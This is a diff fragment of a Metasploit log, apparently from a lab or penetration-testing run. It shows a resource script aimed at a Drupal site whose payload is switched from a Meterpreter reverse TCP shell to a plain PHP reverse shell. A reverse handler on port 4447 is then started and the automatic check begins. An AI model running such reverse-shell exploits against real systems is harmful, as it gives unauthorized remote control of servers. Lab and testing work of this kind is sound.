@@ -4,8 +4,8 @@ msf_rc=0 (drupal)
 --- drupal full log tail
 resource (/tmp/p2/drupal.rc)> set TARGETURI /drupal/
 TARGETURI => /drupal/
-resource (/tmp/p2/drupal.rc)> set PAYLOAD php/meterpreter/reverse_tcp
-PAYLOAD => php/meterpreter/reverse_tcp
+resource (/tmp/p2/drupal.rc)> set PAYLOAD php/reverse_php
+PAYLOAD => php/reverse_php
 resource (/tmp/p2/drupal.rc)> run
 [*] Started reverse TCP handler on 192.168.56.10:4447 
 [*] Running automatic check ("set AutoCheck false" to disable)
